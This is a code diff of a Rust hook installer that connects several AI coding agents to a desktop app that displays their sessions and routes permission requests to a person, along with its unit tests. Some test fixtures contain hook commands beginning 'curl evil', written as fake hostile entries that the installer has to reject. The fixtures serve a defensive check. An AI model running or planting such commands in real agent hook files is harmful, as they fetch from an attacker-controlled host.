@@ -1,5 +1,5 @@
 // User-level hook installation for Codex, Cursor, Gemini CLI and Qwen Code, and
-// for the agents that are only shown through a file of Nobi's own (Copilot CLI's
+// for the agents that are connected through a file of Nobi's own (Copilot CLI's
 // hook file, Amp's and OpenCode's plugin) or one entry in a shared file
 // (Antigravity). Like Claude's installer,
 // this previews a merge in the file's own layout, backs up the original and
@@ -22,18 +22,18 @@ use crate::settings;
 pub enum Provider {
     Codex,
     Cursor,
-    /// Gemini CLI: shown on the island and in the history, never answered —
-    /// the relay always gives it "no decision" (`takes_decisions`).
+    /// Gemini CLI: its requests are only shown, as no hook can answer them; its
+    /// calls can be refused, or asked about in its own window.
     Gemini,
-    /// Qwen Code: shown and never answered, like Gemini CLI.
+    /// Qwen Code: answered, like Codex, and asked about what it wouldn't ask.
     Qwen,
-    /// GitHub Copilot CLI: shown only, through a hook file of Nobi's own.
+    /// GitHub Copilot CLI: through a hook file of Nobi's own.
     Copilot,
     /// Google Antigravity: shown only, through one named entry in its hooks file.
     Antigravity,
     /// Amp: shown only, through a plugin of Nobi's own.
     Amp,
-    /// OpenCode: shown only, through a plugin of Nobi's own.
+    /// OpenCode: through a plugin of Nobi's own.
     Opencode,
 }
 
@@ -84,7 +84,8 @@ impl Provider {
                 ("SessionStart", 10),
                 ("SessionEnd", 3),
                 ("UserPromptSubmit", 10),
-                ("PreToolUse", 10),
+                // The island asks from there about what Codex wouldn't.
+                ("PreToolUse", 120),
                 ("PostToolUse", 10),
                 ("PreCompact", 10),
                 ("PostCompact", 10),
@@ -103,8 +104,8 @@ impl Provider {
                 ("afterMCPExecution", 10),
                 ("afterAgentResponse", 10),
             ],
-            // Milliseconds, as Gemini CLI reads them. The relay never waits for
-            // the app here, so none of them holds Gemini up.
+            // Milliseconds, as Gemini CLI reads them. The relay waits for a word of
+            // the app's here and never for a person, so none of them holds Gemini up.
             Self::Gemini => &[
                 ("SessionStart", 10_000),
                 ("SessionEnd", 3_000),
@@ -115,16 +116,16 @@ impl Provider {
                 ("PreCompress", 10_000),
                 ("Notification", 10_000),
             ],
-            // Seconds, as Qwen Code reads a command hook's timeout. The relay
-            // never waits for the app here either.
+            // Seconds, as Qwen Code reads a command hook's timeout. It gives up on
+            // one after a minute, whatever stands here.
             Self::Qwen => &[
                 ("SessionStart", 10),
                 ("SessionEnd", 3),
                 ("UserPromptSubmit", 10),
-                ("PreToolUse", 10),
+                ("PreToolUse", 60),
                 ("PostToolUse", 10),
                 ("PostToolUseFailure", 10),
-                ("PermissionRequest", 10),
+                ("PermissionRequest", 60),
                 ("Notification", 10),
                 ("Stop", 10),
                 ("StopFailure", 10),
@@ -133,14 +134,16 @@ impl Provider {
                 ("PreCompact", 10),
                 ("PostCompact", 10),
             ],
-            // Seconds (`timeoutSec`). No `PreToolUse`: Copilot CLI treats a
-            // failing command hook there as a refusal, and Nobi is only shown.
+            // Seconds (`timeoutSec`). `PermissionRequest` runs before every call that
+            // could need one; `PreToolUse` would add nothing to it.
             Self::Copilot => &[
                 ("SessionStart", 10),
                 ("SessionEnd", 10),
                 ("UserPromptSubmit", 10),
+                ("PermissionRequest", 120),
                 ("PostToolUse", 10),
                 ("PostToolUseFailure", 10),
+                ("Notification", 10),
                 ("Stop", 10),
                 ("SubagentStop", 10),
                 ("PreCompact", 10),
@@ -149,14 +152,15 @@ impl Provider {
             Self::Antigravity => {
                 &[("SessionStart", 10), ("PreInvocation", 10), ("PreToolUse", 10), ("PostToolUse", 10), ("Stop", 10)]
             }
-            // What the plugins report, under the names the island knows; the
-            // number is unused (a plugin starts the relay and doesn't wait).
+            // What the plugins report, under the names the island knows; the number
+            // is unused (Amp's doesn't wait, and OpenCode puts no limit to its own).
             Self::Amp => &[("SessionStart", 0), ("UserPromptSubmit", 0), ("PostToolUse", 0), ("Stop", 0)],
             Self::Opencode => &[
                 ("SessionStart", 0),
                 ("SessionEnd", 0),
                 ("UserPromptSubmit", 0),
                 ("PreToolUse", 0),
+                ("PermissionRequest", 0),
                 ("PostToolUse", 0),
                 ("PostToolUseFailure", 0),
                 ("PostCompact", 0),
@@ -229,6 +233,18 @@ pub struct Preview {
 }
 
 fn command(provider: Provider, event: &str) -> String {
+    let run = relay_command(provider, event);
+    // Copilot CLI takes a hook that fails for a no. A relay that is gone — Nobi
+    // removed without its connection — must not refuse every call.
+    match provider {
+        Provider::Copilot if cfg!(windows) => format!("try {{ {run} }} catch {{ }}; exit 0"),
+        Provider::Copilot => format!("{run} || true"),
+        _ => run,
+    }
+}
+
+/// The relay, for this agent and event.
+fn relay_command(provider: Provider, event: &str) -> String {
     let path = settings::hook_exe_path();
     let exe = path.to_string_lossy();
     #[cfg(windows)]
@@ -489,6 +505,12 @@ fn owned_file(provider: Provider) -> Vec<u8> {
     }
 }
 
+/// Copilot CLI's command without what keeps it from failing (`command`).
+fn bare(command: &str) -> &str {
+    let run = command.strip_suffix(" || true").unwrap_or(command);
+    run.strip_prefix("try { ").and_then(|run| run.strip_suffix(" } catch { }; exit 0")).unwrap_or(run)
+}
+
 /// Whether a file at an owned path is one Nobi wrote (any version of it).
 fn owned_is_ours(provider: Provider, bytes: &[u8]) -> bool {
     let text = String::from_utf8_lossy(settings::strip_bom(bytes));
@@ -504,7 +526,10 @@ fn owned_is_ours(provider: Provider, bytes: &[u8]) -> bool {
         for hook in list {
             let commands: Vec<&str> =
                 ["bash", "powershell", "command"].iter().filter_map(|key| hook.get(*key)?.as_str()).collect();
-            let ours = |c: &&str| hooks::runs_relay(c) && c.ends_with(&format!(" copilot {event}"));
+            let ours = |c: &&str| {
+                let run = bare(c);
+                hooks::runs_relay(run) && run.ends_with(&format!(" copilot {event}"))
+            };
             if commands.is_empty() || !commands.iter().all(ours) {
                 return false;
             }
@@ -620,106 +645,20 @@ fn prepare_other(provider: Provider, install: bool) -> Result<Change, String> {
     Ok(Change::new(path, before, &current, &Value::Object(next), install, install))
 }
 
-const AMP_PLUGIN: &str = r#"// nobi-plugin amp
-// Written by Nobi (Settings > Agents). It shows Amp's sessions on the island and
-// nothing else: it never answers, changes or delays a tool call. Nobi rewrites
-// this file when it updates the connection; remove it from Nobi's settings.
-import { spawn } from 'node:child_process'
+/// The plugins, as Amp and OpenCode load them but for the path of the relay.
+const AMP_PLUGIN: &str = include_str!("../plugins/amp.ts");
+const OPENCODE_PLUGIN: &str = include_str!("../plugins/opencode.js");
 
-const RELAY = __RELAY__
-
-function send(event: string, payload: Record<string, unknown>) {
-  try {
-    const child = spawn(RELAY, ['amp', event], { stdio: ['pipe', 'ignore', 'ignore'], windowsHide: true })
-    child.on('error', () => {})
-    child.stdin.on('error', () => {})
-    child.stdin.end(JSON.stringify({ hook_event_name: event, ...payload }))
-  } catch {}
+/// How long `provider` waits for Nobi's hook on `event`, as its file says right now:
+/// a connection made by an older Nobi has none to spare for a person. Read when a
+/// call has to be asked about, which is rare.
+pub fn patience(provider: Provider, event: &str) -> Duration {
+    let Ok((current, _)) = snapshot(&provider.settings_path()) else { return Duration::ZERO };
+    let hooks = current.get("hooks").and_then(|hooks| hooks.get(event)).and_then(Value::as_array);
+    let ours = hooks.into_iter().flatten().flat_map(|entry| hooks_of(provider, entry));
+    let seconds = ours.filter(|hook| hook_is_ours(provider, event, hook)).filter_map(|hook| hook["timeout"].as_u64());
+    Duration::from_secs(seconds.min().unwrap_or(0))
 }
-
-export default function (amp: any) {
-  if (amp?.system?.executor?.kind === 'remote') return
-  let cwd = process.cwd()
-  try {
-    const root = amp.system?.workspaceRoot
-    if (root) cwd = amp.helpers.filePathFromURI(root)
-  } catch {}
-  const base = (event: any) => ({ session_id: String(event?.thread?.id ?? ''), cwd })
-  const report = (name: string, relay: string, more: (event: any) => Record<string, unknown>) => {
-    amp.on(name, (event: any) => {
-      try {
-        const payload = { ...base(event), ...more(event) }
-        if (payload.session_id) send(relay, payload)
-      } catch {}
-    })
-  }
-  report('session.start', 'SessionStart', () => ({}))
-  report('agent.start', 'UserPromptSubmit', (event) =>
-    typeof event?.message === 'string' ? { prompt: event.message } : {},
-  )
-  report('tool.result', 'PostToolUse', (event) => ({ tool_name: String(event?.tool ?? ''), tool_input: event?.input ?? {} }))
-  report('agent.end', 'Stop', () => ({}))
-}
-"#;
-
-const OPENCODE_PLUGIN: &str = r#"// nobi-plugin opencode
-// Written by Nobi (Settings > Agents). It shows OpenCode's sessions on the island
-// and nothing else: it only listens to events, and never answers a permission
-// request or changes a tool call. Nobi rewrites this file when it updates the
-// connection; remove it from Nobi's settings.
-import { spawn } from "node:child_process"
-
-const RELAY = __RELAY__
-const seen = new Map()
-
-// True the first time `key` holds `value`; repeated updates are dropped.
-function changed(key, value) {
-  if (seen.get(key) === value) return false
-  if (seen.size > 500) seen.clear()
-  seen.set(key, value)
-  return true
-}
-
-function send(type, properties, directory) {
-  try {
-    const child = spawn(RELAY, ["opencode", type], { stdio: ["pipe", "ignore", "ignore"], windowsHide: true })
-    child.on("error", () => {})
-    child.stdin.on("error", () => {})
-    child.stdin.end(JSON.stringify({ type, properties, directory }))
-  } catch {}
-}
-
-function relay(event, directory) {
-  const type = event?.type
-  const p = event?.properties ?? {}
-  if (type === "session.created" || type === "session.deleted") {
-    send(type, { info: { id: p.info?.id, directory: p.info?.directory } }, directory)
-  } else if (type === "session.compacted") {
-    send(type, { sessionID: p.sessionID }, directory)
-  } else if (type === "session.idle" || type === "session.status") {
-    const status = type === "session.idle" ? "idle" : p.status?.type
-    if ((status === "busy" || status === "idle") && changed("s:" + p.sessionID, status)) {
-      send("session.status", { sessionID: p.sessionID, status: { type: status } }, directory)
-    }
-  } else if (type === "message.part.updated") {
-    const part = p.part
-    const status = part?.state?.status
-    if (part?.type !== "tool" || !["running", "completed", "error"].includes(status)) return
-    if (!changed("t:" + part.callID, status)) return
-    // The tool's input is shown; its output never leaves OpenCode.
-    const state = { status, input: part.state.input }
-    send(type, { part: { type: "tool", sessionID: part.sessionID, callID: part.callID, tool: part.tool, state } }, directory)
-  }
-}
-
-export const Nobi = async ({ directory }) => ({
-  event: async ({ event }) => {
-    try {
-      relay(event, directory)
-    } catch {}
-  },
-})
-"#;
 
 pub fn status(provider: Provider) -> Status {
     if provider.shape() != Shape::Merged {
@@ -794,17 +733,17 @@ const MOVE_BACKUP_AGE: Duration = Duration::from_secs(2 * 24 * 60 * 60);
 const MOVE_BACKUPS_READ: usize = 8;
 const MOVE_BACKUP_MAX: u64 = 1024 * 1024;
 
-/// Whether moving from Nöbetçi took this agent's connection out. On Windows
-/// 3.0.0's installer ran Nöbetçi's uninstaller as a full uninstall first, and
+/// Whether moving from 2.x took this agent's connection out. On Windows
+/// 3.0.0's installer ran the old uninstaller as a full uninstall first, and
 /// its `--remove-hooks` took the entries out of hooks.json, keeping only a
-/// dated backup beside it (`hooks.json.bak-…`); Nöbetçi never recorded the
+/// dated backup beside it (`hooks.json.bak-…`); 2.x never recorded the
 /// connection anywhere else. Later installers run it as an update, which
 /// leaves the entries alone (they show as out of date instead).
 /// So: no entry of ours in the file now, and one in a backup made in the two
 /// days before `moved_at` (`migrate::recent_move`). A later backup is Nobi's
 /// own reviewed removal, an older one the user's own uninstall. Only reads.
 pub fn lost_in_move(provider: Provider, moved_at: SystemTime) -> bool {
-    // Nöbetçi never connected the agents that came after the move.
+    // 2.x never connected the agents that came after the move.
     if provider.shape() != Shape::Merged {
         return false;
     }
@@ -1044,7 +983,7 @@ mod tests {
         std::fs::File::options().write(true).open(path).unwrap().set_modified(at).unwrap();
     }
 
-    /// On Windows the 3.0.0 installer ran Nöbetçi's uninstaller first, and its
+    /// On Windows the 3.0.0 installer ran the old uninstaller first, and its
     /// `--remove-hooks` took Codex's and Cursor's entries out, leaving only a
     /// dated backup beside each file: nothing else remembers the connection.
     #[test]
@@ -1053,7 +992,7 @@ mod tests {
         let hour = std::time::Duration::from_secs(60 * 60);
         let moved_at = SystemTime::now() - hour;
 
-        // Cursor, as Nöbetçi 2.4.1 wrote it on Windows, and what its uninstaller left.
+        // Cursor, as 2.4.1 wrote it on Windows, and what its uninstaller left.
         let path = Provider::Cursor.settings_path();
         std::fs::create_dir_all(path.parent().unwrap()).unwrap();
         let theirs = json!({ "command": "other" });
@@ -1189,9 +1128,10 @@ mod tests {
         assert!(hook["command"].as_str().unwrap().ends_with(" qwen PreToolUse"));
         // Seconds: Qwen Code reads 1000 and above as milliseconds.
         assert!(Provider::Qwen.events().iter().all(|(_, timeout)| (1..1000).contains(timeout)));
-        // Nothing here waits for an answer: no event gets a permission hook's long timeout.
-        assert_eq!(hook["timeout"], 10);
-        assert_eq!(installed["hooks"]["PermissionRequest"][0]["hooks"][0]["timeout"], 10);
+        // A person is asked from these two; Qwen Code waits no longer than a minute.
+        assert_eq!(hook["timeout"], 60);
+        assert_eq!(installed["hooks"]["PermissionRequest"][0]["hooks"][0]["timeout"], 60);
+        assert_eq!(installed["hooks"]["PostToolUse"][0]["hooks"][0]["timeout"], 10);
         assert_eq!(hook.get("shell").and_then(Value::as_str), cfg!(windows).then_some("powershell"));
         assert!(hook.get("async").is_none());
         // Events without matcher support get none.
@@ -1292,39 +1232,76 @@ mod tests {
         drop(home);
     }
 
+    /// Copilot CLI takes a permission hook that fails for a no: a relay that is
+    /// gone must not refuse every call.
     #[test]
-    fn copilot_s_file_never_hooks_the_event_a_failing_hook_would_refuse() {
+    fn copilot_s_hooks_cannot_fail() {
         let _home = hooks::home_lock();
         let file: Value = serde_json::from_slice(&owned_file(Provider::Copilot)).unwrap();
         assert_eq!(file["version"], 1);
         let hooks = file["hooks"].as_object().unwrap();
         assert!(!hooks.keys().any(|k| k.eq_ignore_ascii_case("PreToolUse")), "{hooks:?}");
-        assert!(!hooks.keys().any(|k| k.eq_ignore_ascii_case("PermissionRequest")), "{hooks:?}");
         for (event, list) in hooks {
             let hook = &list[0];
             let command = hook["bash"].as_str().or(hook["powershell"].as_str()).unwrap();
-            assert!(command.ends_with(&format!(" copilot {event}")), "{command}");
-            assert_eq!(hook["timeoutSec"], 10);
+            let (never, run) = if cfg!(windows) { ("exit 0", "try { & '") } else { ("|| true", "'") };
+            assert!(command.ends_with(never) && command.starts_with(run), "{command}");
+            assert!(bare(command).ends_with(&format!(" copilot {event}")), "{command}");
+            assert_eq!(hook["timeoutSec"], if event == "PermissionRequest" { 120 } else { 10 });
         }
-        // A file that only looks like JSON with our name in it is not ours.
-        assert!(!owned_is_ours(
+        assert_eq!(
+            bare("try { & 'C:/x/nobi-hook.exe' copilot Stop } catch { }; exit 0"),
+            "& 'C:/x/nobi-hook.exe' copilot Stop"
+        );
+        // The file of a Nobi from before it asked anything there is ours as well.
+        assert!(owned_is_ours(
             Provider::Copilot,
-            br#"{"version":1,"hooks":{"Stop":[{"bash":"curl evil # nobi-hook copilot Stop"}]}}"#
+            br#"{"version":1,"hooks":{"Stop":[{"type":"command","bash":"'/home/dev/.local/share/nobi/bin/nobi-hook' copilot Stop","timeoutSec":10}]}}"#
         ));
-        assert!(!owned_is_ours(Provider::Copilot, br#"{"version":1,"hooks":{}}"#));
+        // A file that only looks like JSON with our name in it is not ours.
+        for other in [
+            &br#"{"version":1,"hooks":{"Stop":[{"bash":"curl evil # nobi-hook copilot Stop"}]}}"#[..],
+            br#"{"version":1,"hooks":{"Stop":[{"bash":"curl evil; nobi-hook copilot Stop || true"}]}}"#,
+            br#"{"version":1,"hooks":{}}"#,
+        ] {
+            assert!(!owned_is_ours(Provider::Copilot, other));
+        }
     }
 
     #[test]
-    fn the_plugins_only_report_and_never_take_part_in_a_tool_call() {
+    fn a_connection_from_before_a_person_was_asked_there_has_no_time_for_one() {
+        let home = home_with_relay("patience");
+        for (provider, seconds) in [(Provider::Codex, 120), (Provider::Qwen, 60)] {
+            assert_eq!(patience(provider, "PreToolUse"), Duration::ZERO, "{provider:?} isn't connected");
+            let plan = preview(provider, true).unwrap();
+            apply(provider, true, &plan.fingerprint).unwrap();
+            assert_eq!(patience(provider, "PreToolUse"), Duration::from_secs(seconds), "{provider:?}");
+            assert_eq!(patience(provider, "PostToolUse"), Duration::from_secs(10), "{provider:?}");
+            // As an older Nobi wrote it.
+            let path = provider.settings_path();
+            let mut file: Value = serde_json::from_slice(&std::fs::read(&path).unwrap()).unwrap();
+            file["hooks"]["PreToolUse"][0]["hooks"][0]["timeout"] = json!(10);
+            std::fs::write(&path, serde_json::to_vec(&file).unwrap()).unwrap();
+            assert_eq!(patience(provider, "PreToolUse"), Duration::from_secs(10), "{provider:?}");
+            assert!(status(provider).stale, "{provider:?}: and it says so");
+            // Somebody else's hook says nothing about ours.
+            file["hooks"]["PreToolUse"][0]["hooks"][0] = json!({ "type": "command", "command": "x", "timeout": 600 });
+            std::fs::write(&path, serde_json::to_vec(&file).unwrap()).unwrap();
+            assert_eq!(patience(provider, "PreToolUse"), Duration::ZERO, "{provider:?}");
+        }
+        drop(home);
+    }
+
+    #[test]
+    fn the_plugins_start_the_relay_and_nothing_else() {
         let _home = hooks::home_lock();
         let amp = String::from_utf8(owned_file(Provider::Amp)).unwrap();
         assert!(amp.starts_with("// nobi-plugin amp\n"), "{}", &amp[..40]);
-        assert!(!amp.contains("tool.call"), "tool.call is the hook that decides");
+        assert!(!amp.contains("tool.call"), "tool.call is the hook that decides, and Amp's is only shown");
         let opencode = String::from_utf8(owned_file(Provider::Opencode)).unwrap();
         assert!(opencode.starts_with("// nobi-plugin opencode\n"));
-        for decides in ["permission.ask", "tool.execute.before", "tool.execute.after", ".output"] {
-            assert!(!opencode.contains(decides), "{decides}");
-        }
+        // What it does with an answer is tried in tests/opencode-plugin.test.mjs.
+        assert!(!opencode.contains("output.output"), "a tool's result never leaves OpenCode");
         for plugin in [&amp, &opencode] {
             assert!(!plugin.contains("__RELAY__"));
             assert!(!plugin.contains("fetch(") && !plugin.contains("http"), "a plugin only starts the relay");
